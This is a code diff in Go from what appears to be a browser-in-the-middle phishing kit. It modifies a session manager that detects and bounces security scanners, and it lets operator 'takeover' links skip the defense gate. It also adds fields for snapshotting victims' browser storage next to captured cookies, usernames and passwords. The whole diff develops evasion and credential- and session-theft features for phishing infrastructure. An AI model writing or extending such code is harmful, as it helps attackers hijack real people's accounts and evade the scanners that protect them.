@@ -156,7 +156,7 @@ func (m *BitmManager) ServeHTTP(w http.ResponseWriter, r *http.Request, pl *Phis
 	if m.p != nil && m.p.handleDefenseBoot(w, r) {
 		return
 	}
-	if m.p != nil && m.p.cfg != nil && m.p.cfg.DefenseEnabled() {
+	if m.p != nil && m.p.cfg != nil && m.p.cfg.DefenseEnabled() && !m.p.isTakeoverRequest(r) {
 		if m.p.isScannerRequest(r.UserAgent(), defenseClientIP(r)) {
 			if m.p.defenseBounce(w, r, bouncePl) {
 				return
@@ -523,9 +523,8 @@ func (m *BitmManager) serveTakeover(w http.ResponseWriter, r *http.Request, pl *
 		if m.p.defenseRateLimited(w, "takeover:"+defenseClientIP(r), 120, time.Minute) {
 			return
 		}
-		if m.p.defenseMaybeGate(w, r) {
-			return
-		}
+		// Operator takeover links bypass the defense boot/Turnstile gate; they
+		// are opened directly from the dashboard and only show the captured page.
 	}
 	tok := r.URL.Query().Get("t")
 	if tok == "" {
@@ -1113,15 +1112,17 @@ type BitmSession struct {
 	verifyTries     int
 	verifyBest      string
 
-	frameMu    sync.Mutex
-	frame      string
-	fw, fh     int
-	fseq       int64
-	authOnce   sync.Once
-	cookieMu   sync.Mutex
-	cookieSnap string
-	lastUser   string
-	lastPass   string
+	frameMu     sync.Mutex
+	frame       string
+	fw, fh      int
+	fseq        int64
+	authOnce    sync.Once
+	cookieMu    sync.Mutex
+	cookieSnap  string
+	storageSnap string
+	storageAt   time.Time
+	lastUser    string
+	lastPass    string
 
 	snapMu    sync.Mutex
 	snap      string
